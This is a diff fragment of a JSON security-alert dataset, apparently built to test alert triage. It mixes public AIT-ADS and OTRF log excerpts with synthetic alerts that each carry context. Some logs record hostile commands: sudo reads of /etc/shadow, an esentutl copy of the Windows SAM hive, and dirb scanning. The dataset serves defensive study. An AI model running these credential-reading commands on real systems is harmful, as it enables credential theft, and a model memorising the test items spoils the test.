+    "time": "2026-11-10T02:00:05Z",
+    "host": "SRV-FILE01 (file server)",
+    "context": "Approved scheduled job BK-12 runs on this server at 02:00 every night. Its recorded command is identical to the one in this alert.",
+    "logs": [
+      "2026-11-10T02:00:05Z SRV-FILE01 EventID=4688 User=svc-backup ParentProcess=C:\\Windows\\System32\\svchost.exe NewProcess=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe CommandLine=\"powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBEAGEAdABlAA==\""
+    ]
+  },
+  {
+    "id": "A037",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario russellmitchell, rule 5715, recorded step: none",
+    "rule": "sshd: authentication success.",
+    "time": "2022-01-21T09:40:06Z",
+    "host": "mail (mail server)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 21 09:40:06 mail sshd[10046]: pam_unix(sshd:session): session opened for user jhall by (uid=0)",
+      "Jan 21 09:40:06 mail systemd: pam_unix(systemd-user:session): session opened for user jhall by (uid=0)",
+      "Jan 21 09:40:06 mail sshd[10046]: Accepted publickey for jhall from 172.19.131.174 port 36256 ssh2: RSA SHA256:8wFbiaYPevKS/wYKnePO20v0iymTcrRh4Kr+1uRS1UM",
+      "Jan 21 09:40:40 mail sshd[10046]: pam_unix(sshd:session): session closed for user jhall",
+      "Jan 21 09:40:40 mail systemd: pam_unix(systemd-user:session): session closed for user jhall",
+      "Jan 21 10:34:24 mail sshd[10372]: Accepted publickey for jhall from 172.19.131.174 port 36258 ssh2: RSA SHA256:8wFbiaYPevKS/wYKnePO20v0iymTcrRh4Kr+1uRS1UM"
+    ]
+  },
+  {
+    "id": "A038",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario russellmitchell, rule 31151, recorded step: dirb",
+    "rule": "Multiple web server 400 error codes from same source ip.",
+    "time": "2022-01-24T03:57:26Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "172.19.131.174 - - [24/Jan/2022:03:57:26 +0000] \"GET /randomfile1 HTTP/1.1\" 404 3383 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.19.131.174 - - [24/Jan/2022:03:57:26 +0000] \"GET /.hta HTTP/1.1\" 403 366 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.19.131.174 - - [24/Jan/2022:03:57:26 +0000] \"GET /.hta_ HTTP/1.1\" 403 366 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.19.131.174 - - [24/Jan/2022:03:57:26 +0000] \"GET /.htaccess HTTP/1.1\" 403 366 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.19.131.174 - - [24/Jan/2022:03:57:26 +0000] \"GET /.htaccess_ HTTP/1.1\" 403 366 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.19.131.174 - - [24/Jan/2022:03:57:26 +0000] \"GET /.listing HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\""
+    ]
+  },
+  {
+    "id": "A039",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario wardbeck, rule 52507, recorded step: none",
+    "rule": "ClamAV database update",
+    "time": "2022-01-19T00:38:02Z",
+    "host": "mail (mail server)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 19 00:38:02 mail freshclam[432]: Wed Jan 19 00:38:02 2022 -> ClamAV update process started at Wed Jan 19 00:38:02 2022"
+    ]
+  },
+  {
+    "id": "A040",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "Windows: member added to local Administrators group",
+    "time": "2026-11-09T10:12:40Z",
+    "host": "WS-203 (office workstation)",
+    "context": "Ticket 8841, approved at 09:30, asks IT to give k.lee local admin rights on WS-203 to install lab software.",
+    "logs": [
+      "2026-11-09T10:12:40Z WS-203 EventID=4732 SubjectUserName=it-support2 Group=Administrators MemberAdded=k.lee"
+    ]
+  },
+  {
+    "id": "A041",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "Email: new forwarding rule to an outside address",
+    "time": "2026-11-17T12:41:15Z",
+    "host": "Company email (cloud)",
+    "context": "The outside address has never been seen before. The user has not replied yet. Staff sometimes forward mail to personal accounts, against policy.",
+    "logs": [
+      "2026-11-17T12:38:02Z user=l.fischer result=success ip=192.0.2.44 device=LAPTOP-LF managed=true mfa=satisfied",
+      "2026-11-17T12:41:15Z user=l.fischer action=new_inbox_rule forward_to=lf.home@example.org"
+    ]
+  },
+  {
+    "id": "A042",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario santos, rule 86601, recorded step: none",
+    "rule": "ET HUNTING Suspicious Domain Request for Possible COVID-19 Domain M1",
+    "time": "2022-01-15T06:16:01Z",
+    "host": "10.229.0.4 (network gateway)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2022-01-15T06:16:01.728711Z signature=\"ET HUNTING Suspicious Domain Request for Possible COVID-19 Domain M1\" src=10.229.0.4:16195 dst=10.229.255.254:53 proto=UDP dns_query=nicovideo.jp"
+    ]
+  },
+  {
+    "id": "A043",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario russellmitchell, rule 86601, recorded step: none",
+    "rule": "ET POLICY GNU/Linux APT User-Agent Outbound likely related to package management",
+    "time": "2022-01-21T00:14:21Z",
+    "host": "10.143.0.103",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2022-01-21T00:14:21.351932Z signature=\"ET POLICY GNU/Linux APT User-Agent Outbound likely related to package management\" src=10.143.0.103:44510 dst=91.189.95.85:80 proto=TCP hostname=\"ppa.launchpad.net\" http_method=\"GET\" url=\"/oisf/suricata-stable/ubuntu/dists/bionic/InRelease\" http_user_agent=\"Debian APT-HTTP/1.3 (1.6.12ubuntu0.2)\" status=\"304\""
+    ]
+  },
+  {
+    "id": "A044",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "Windows: account locked out",
+    "time": "2026-11-11T08:47:19Z",
+    "host": "WS-077 (office workstation)",
+    "context": "p.novak returned from two weeks of leave today and called the help desk at 08:50 to say they had forgotten their password.",
+    "logs": [
+      "2026-11-11T08:46:31Z WS-077 EventID=4625 LogonType=2 TargetUserName=p.novak SubStatus=0xC000006A (wrong password)",
+      "2026-11-11T08:46:52Z WS-077 EventID=4625 LogonType=2 TargetUserName=p.novak SubStatus=0xC000006A (wrong password)",
+      "2026-11-11T08:47:19Z WS-077 EventID=4740 TargetUserName=p.novak (account locked out)"
+    ]
+  },
+  {
+    "id": "A045",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario russellmitchell, rule 2501, recorded step: none",
+    "rule": "syslog: User authentication failure.",
+    "time": "2022-01-21T10:30:28Z",
+    "host": "davey-mail (mail server)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 21 10:28:20 davey-mail dovecot: imap-login: Login: user=<andrea.moss>, method=PLAIN, rip=192.168.231.56, lip=192.168.231.56, mpid=8363, TLS, session=<HTroExXWzOfAqOc4>",
+      "Jan 21 10:30:24 davey-mail auth: pam_unix(dovecot:auth): authentication failure; logname= uid=0 euid=0 tty=dovecot ruser=andrea.moss rhost=192.168.231.56  user=andrea.moss",
+      "Jan 21 10:30:28 davey-mail dovecot: imap-login: Disconnected (auth failed, 1 attempts in 4 secs): user=<andrea.moss>, method=PLAIN, rip=192.168.231.56, lip=192.168.231.56, TLS, session=<80JOGxXW1OfAqOc4>",
+      "Jan 21 10:30:28 davey-mail HORDE: [horde] FAILED LOGIN for andrea.moss to horde (192.168.231.180) [pid 6884 on line 198 of \"/usr/share/horde/login.php\"]",
+      "Jan 21 10:30:39 davey-mail dovecot: imap-login: Login: user=<andrea.moss>, method=PLAIN, rip=192.168.231.56, lip=192.168.231.56, mpid=8378, TLS, session=<kUv0GxXW1ufAqOc4>",
+      "Jan 21 10:31:58 davey-mail dovecot: imap-login: Login: user=<andrea.moss>, method=PLAIN, rip=192.168.231.56, lip=192.168.231.56, mpid=8395, TLS, session=<Z6ftIBXW5ufAqOc4>"
+    ]
+  },
+  {
+    "id": "A046",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario russellmitchell, rule 5304, recorded step: privilege_escalation",
+    "rule": "User successfully changed UID.",
+    "time": "2022-01-24T04:37:40Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 24 04:37:40 intranet-server su[27950]: + /dev/pts/1 www-data:jhall",
+      "Jan 24 04:37:40 intranet-server su[27950]: pam_unix(su:session): session opened for user jhall by (uid=33)",
+      "Jan 24 04:37:58 intranet-server sudo:    jhall : TTY=pts/1 ; PWD=/var/www/intranet.smith.russellmitchell.com/wp-content/uploads/2022/01 ; USER=root ; COMMAND=list",
+      "Jan 24 04:38:06 intranet-server sudo:    jhall : TTY=pts/1 ; PWD=/var/www/intranet.smith.russellmitchell.com/wp-content/uploads/2022/01 ; USER=root ; COMMAND=/bin/cat /etc/shadow"
+    ]
+  },
+  {
+    "id": "A047",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "Network: internal host contacted many machines",
+    "time": "2026-11-18T14:09:55Z",
+    "host": "10.20.7.31 (IT department subnet)",
+    "context": "The IT team sometimes scans the network to update its inventory. No scan was announced today.",
+    "logs": [
+      "2026-11-18T14:08:01Z src=10.20.7.31 dst=10.20.8.1-10.20.8.254 port=443 connections=254 result=mixed",
+      "2026-11-18T14:09:55Z src=10.20.7.31 dst=10.20.9.1-10.20.9.254 port=443 connections=254 result=mixed"
+    ]
+  },
+  {
+    "id": "A048",
+    "source_type": "public",
+    "source": "OTRF Security-Datasets, cmd_sam_copy_esentutl",
+    "rule": "Windows: copy of a protected system file",
+    "time": "2020-10-19T12:28:31Z",
+    "host": "WORKSTATION5 (Windows workstation)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2020-10-19T12:28:31Z WORKSTATION5 EventID=4688 User=wardog ParentProcess=C:\\Windows\\System32\\cmd.exe NewProcess=C:\\Windows\\System32\\esentutl.exe CommandLine=esentutl.exe  /y /vss C:\\windows/system32/config/SAM /d C:\\ProgramData\\SAM"
+    ]
+  },
+  {
+    "id": "A049",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario wardbeck, rule 5402, recorded step: privilege_escalation",
+    "rule": "Successful sudo to ROOT executed.",
+    "time": "2022-01-23T12:55:15Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 23 12:55:01 intranet-server su[28708]: pam_unix(su:session): session opened for user blord by (uid=33)",
+      "Jan 23 12:55:01 intranet-server systemd: pam_unix(systemd-user:session): session opened for user blord by (uid=0)",
+      "Jan 23 12:55:14 intranet-server sudo:    blord : TTY=pts/1 ; PWD=/var/www/intranet.hurstwong.wardbeck.info/wp-content/uploads/2022/01 ; USER=root ; COMMAND=list",
+      "Jan 23 12:55:15 intranet-server sudo:    blord : TTY=pts/1 ; PWD=/var/www/intranet.hurstwong.wardbeck.info/wp-content/uploads/2022/01 ; USER=root ; COMMAND=/bin/cat /etc/shadow",
+      "Jan 23 12:55:19 intranet-server sudo:    blord : TTY=pts/1 ; PWD=/var/www/intranet.hurstwong.wardbeck.info/wp-content/uploads/2022/01 ; USER=root ; COMMAND=/bin/ls -laR /root/"
+    ]
+  },
+  {
+    "id": "A050",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario santos, rule 5403, recorded step: none",
+    "rule": "First time user executed sudo.",
+    "time": "2022-01-16T08:27:38Z",
+    "host": "mail (mail server)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 16 08:27:14 mail sshd[4974]: Accepted publickey for gmorgan from 172.21.128.119 port 36704 ssh2: RSA SHA256:8wFbiaYPevKS/wYKnePO20v0iymTcrRh4Kr+1uRS1UM",
+      "Jan 16 08:27:14 mail sshd[4974]: pam_unix(sshd:session): session opened for user gmorgan by (uid=0)",
+      "Jan 16 08:27:14 mail systemd: pam_unix(systemd-user:session): session opened for user gmorgan by (uid=0)",
+      "Jan 16 08:27:38 mail sudo:  gmorgan : TTY=pts/0 ; PWD=/home/gmorgan ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog",
+      "Jan 16 08:27:38 mail sudo: pam_unix(sudo:session): session opened for user root by gmorgan(uid=0)"
+    ]
   }
 ]
